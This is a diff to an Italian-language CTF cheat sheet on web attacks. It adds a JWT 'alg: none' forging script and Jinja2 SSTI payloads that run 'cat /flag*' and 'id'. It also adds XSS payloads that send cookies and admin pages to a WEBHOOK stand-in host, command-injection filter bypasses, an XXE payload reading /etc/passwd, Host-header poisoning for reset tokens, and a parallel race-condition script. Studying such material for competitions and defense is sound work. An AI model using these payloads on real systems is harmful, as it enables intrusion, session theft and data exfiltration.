@@ -8,16 +8,28 @@ tags:
   - xss
   - idor
   - enumeration
+  - graphql
+  - xxe
+  - prototype-pollution
 ---
 
-# 🌐 Web – Auth, Cookie/JWT, SSTI, OWASP & Enumeration
+# 🌐 Web – Auth, Cookie/JWT, SSTI, OWASP & API Moderne
 
 ← Torna a [[00_INDEX_GARA]]
 
 > [!info] Quando aprire questo file
-> Quando analizzi un'app web moderna (**Flask, FastAPI, Node/Express**), devi fare **directory/vhost discovery**, ispezionare **Cookie o JWT**, o verificare **SSTI, XSS, CSRF, SSRF, IDOR, Command Injection e Race Condition**.
+> Quando analizzi un'app web moderna (**Flask, FastAPI, Node/Express**), devi fare **directory/vhost discovery**, ispezionare **Cookie o JWT**, o verificare **SSTI, XSS, CSRF, SSRF, IDOR, Command Injection, Logic Flaws / Race Condition, GraphQL, XXE e Prototype Pollution**.
 
-**Mappa rapida:** [[#1. Web Enumeration & Discovery (Black-Box)]] · [[#2. Cookie, Sessioni Flask & JWT]] · [[#3. SSTI (Server-Side Template Injection)]] · [[#4. XSS, CSRF, IDOR, SSRF & Command Injection]] · [[#5. Logic Flaws & Race Condition (TOCTOU)]]
+**Mappa rapida:** [[#1. Web Enumeration & Discovery (Black-Box)]] · [[#2. Cookie, Sessioni Flask & JWT]] · [[#3. SSTI (Server-Side Template Injection)]] · [[#4. XSS, CSRF, IDOR, SSRF & Command Injection]] · [[#5. Logic Flaws & Race Condition (TOCTOU)]] · [[#6. API Moderne: GraphQL, XXE & Prototype Pollution]]
+
+| Cosa vedi nell'app / nel sorgente | Salta subito a |
+| :--- | :--- |
+| **App black-box / pagine nascoste / sottodomini / `/.git/`** | [[#1. Web Enumeration & Discovery (Black-Box)]] |
+| **Cookie (`session=...`), Flask, header `Authorization: Bearer` (JWT)** | [[#2. Cookie, Sessioni Flask & JWT]] |
+| **Testo utente riflesso in pagina / `render_template_string` / `{{ }}`** | [[#3. SSTI (Server-Side Template Injection)]] |
+| **Bot admin, campo URL (`fetch`/`requests`), ID numerici `/api/10`, ping/shell** | [[#4. XSS, CSRF, IDOR, SSRF & Command Injection]] |
+| **Saldo/coupon/voti, reset password (`Host`), SPA admin, parametri duplicati** | [[#5. Logic Flaws & Race Condition (TOCTOU)]] |
+| **Endpoint `/graphql`, input XML, merge oggetti JSON su Node.js** | [[#6. API Moderne: GraphQL, XXE & Prototype Pollution]] |
 
 ---
 
@@ -80,6 +92,21 @@ echo "<PAYLOAD_BASE64URL>" | tr '_-' '/+' | base64 -d 2>/dev/null
 - **`kid` Injection:** testa Path Traversal (`"kid": "../../dev/null"` firmando con chiave vuota) o SQLi nell'header `kid`.
 - **Audit sorgente:** cerca `verify_signature: False`, `SECRET_KEY` hardcoded o assenza di `algorithms=[...]` in `jwt.decode()`.
 
+```python
+# Forging rapido JWT in Python (alg: none oppure HS256 / Key Confusion)
+import base64, json, jwt
+
+def b64u(obj: dict) -> str:
+    return base64.urlsafe_b64encode(json.dumps(obj).encode()).rstrip(b"=").decode()
+
+# 1) alg: none (senza firma, lascia il punto finale)
+token_none = f"{b64u({'alg': 'none', 'typ': 'JWT'})}.{b64u({'user': 'admin'})}."
+
+# 2) HS256 con segreto noto o chiave pubblica RSA (Key Confusion)
+# key = open("public.pem").read()
+# token_hs = jwt.encode({"user": "admin"}, key, algorithm="HS256")
+```
+
 ---
 
 ## 3. SSTI (Server-Side Template Injection)
@@ -91,10 +118,15 @@ Invia il polyglot `{{7*7}}` `${7*7}` `<%= 7*7 %>` `#{7*7}`:
 
 ### Payload Jinja2 (Flask)
 ```python
+# Prima prova: spesso SECRET_KEY o FLAG sono già in config!
+{{ config }}
+{{ config.items() }}
+
 # Lettura file / esecuzione comandi
 {{ cycler.__init__.__globals__.os.popen('cat /flag*').read() }}
 {{ lipsum.__globals__['os'].popen('id').read() }}
 {{ namespace.__init__.__globals__.os.popen('id').read() }}
+{{ self.__init__.__globals__['__builtins__']['__import__']('os').popen('id').read() }}
 ```
 *(Se filtra parole o caratteri: `.` → `['__globals__']` o `|attr('__globals__')`; `_` → passa la stringa via query param `?a=__globals__` usando `request.args.a`; `{{ }}` → `{% print(...) %}`).*
 
@@ -110,6 +142,9 @@ Invia il polyglot `{{7*7}}` `${7*7}` `<%= 7*7 %>` `#{7*7}`:
   <script>fetch('https://WEBHOOK/?c='+encodeURIComponent(document.cookie))</script>
   ```
 - Senza tag `<script>`: `<img src=x onerror="fetch('...')">`, `<svg onload="...">`.
+- **Se `<` e `>` sono filtrati** ma sei dentro un attributo HTML (`src="..."` o `href="..."`):
+  - Immagine: `x" onerror="document.forms[0].submit()`
+  - Link `<a>` (senza bisogno di click!): `" autofocus="true" onfocus="fetch('...')" `
 - Se `HttpOnly` protegge il cookie, fai leggere una pagina riservata dal bot:
   ```html
   <script>fetch('/admin').then(r=>r.text()).then(t=>fetch('https://WEBHOOK',{method:'POST',body:t}))</script>
@@ -131,14 +166,47 @@ Invia il polyglot `{{7*7}}` `${7*7}` `<%= 7*7 %>` `#{7*7}`:
   - Schemi alternativi: `file:///etc/passwd`, `gopher://`
 - **Bypass blacklist IP:** `127.1`, `2130706433` (decimale), `0x7f000001`, dominio che risolve a `127.0.0.1` (`localtest.me`), oppure redirect HTTP `302` da un tuo endpoint verso `http://127.0.0.1/`.
 
-### OS Command Injection
+### OS Command Injection & Shell Filter Bypass
 - **Separatori:** `; id`, `| id`, `|| id`, `&& id`, `` `id` ``, `$(id)`, newline `%0a`.
 - **Bypass spazi:** `${IFS}` (`cat${IFS}/flag.txt`), `<` (`cat</flag.txt`).
 - **Bypass blacklist (`flag`, `cat`):** `c'a't /fl''ag*`, `tac`, `head`, `tail`, `base64 /fl?g.txt`.
+- **Bypass blacklist severa con globbing (`?` / `*`):** se quasi tutte le lettere sono bloccate (es. hai solo `/?*` + poche lettere), usa wildcard per raggiungere binari e file: `/?s?/???/l?ss ?l??` (`/usr/bin/less flag`) o `/bin/c?t ?l??`.
 
 ---
 
 ## 5. Logic Flaws & Race Condition (TOCTOU)
 
-- **Manipolazione workflow / prezzi:** verifica se puoi saltare step intermedi di un flusso multi-step o modificare prezzi/quantità nel body JSON.
-- **Race Condition (Check-Then-Act):** quando il server fa `SELECT balance` → `if balance >= price` → `UPDATE balance` senza transazioni atomiche (`UPDATE ... WHERE balance >= ?` o `SELECT ... FOR UPDATE`), invia richieste parallele (es. *Burp Intruder / Turbo Intruder* o `threading`/`asyncio` in Python) per riscattare più volte coupon o prelievi.
+- **Manipolazione workflow / prezzi / cookie oracle:** verifica se puoi saltare step intermedi, modificare `is_admin` / timestamp nei cookie non firmati, o osservare la **lunghezza del cookie** restituito (se cambia quando indovini una scelta, fa da oracolo!).
+- **`Host` Header Poisoning:** su reset password / magic-link email, prova a cambiare l'header `Host: tuo-webhook.tld` (se Nginx/backend usa `$_SERVER['HTTP_HOST']`, il link con il token admin arriverà a te).
+- **HTTP Parameter Pollution (HPP):** su URL generati e firmati da parametri utente, invia `id=1%26id%3D6` (`1&id=6`): controlli come `intval()` vedono `1`, mentre `$_GET['id']` su PHP prende l'**ultimo** valore (`6`).
+- **SPA / Client-side Auth Check:** se il frontend nasconde una tab admin (`if (res.is_admin)`), chiama direttamente gli endpoint API `/api/admin` dal terminale — spesso il server non verifica i permessi.
+- **Race Condition (Check-Then-Act & `express-session`):** quando il server fa `SELECT balance` → `if balance >= price` → `UPDATE balance` senza transazioni atomiche, oppure su Node `express-session` con `resave: true` (una `GET /` parallela a `POST /buy` sovrascrive la sessione ripristinando il saldo vecchio!), invia richieste parallele:
+
+```python
+from concurrent.futures import ThreadPoolExecutor
+import requests
+
+with requests.Session() as s:
+    # s.post("http://target/login", data={...})  # se serve sessione autenticata
+    def hit(_):
+        return s.post("http://target/redeem", json={"code": "GIFT50"}, timeout=10).text
+
+    with ThreadPoolExecutor(max_workers=20) as ex:
+        print(list(ex.map(hit, range(20))))
+```
+
+---
+
+## 6. API Moderne: GraphQL, XXE & Prototype Pollution
+
+- **GraphQL (`/graphql`):** se attivo, testa una query di **Introspection** per scoprire tutte le query, mutation e campi nascosti:
+  ```graphql
+  { __schema { types { name fields { name } } } }
+  ```
+- **XXE (XML External Entity):** se un endpoint accetta XML, verifica se risolve entità esterne (`file:///etc/passwd` o `php://filter/...`):
+  ```xml
+  <?xml version="1.0"?>
+  <!DOCTYPE root [ <!ENTITY xxe SYSTEM "file:///etc/passwd"> ]>
+  <root>&xxe;</root>
+  ```
+- **Prototype Pollution (Node.js / Express):** in oggetti JSON/merge ricorsivi non validati, testa chiavi `"__proto__"` o `"constructor": {"prototype": {"isAdmin": true}}` per inquinare proprietà di default.
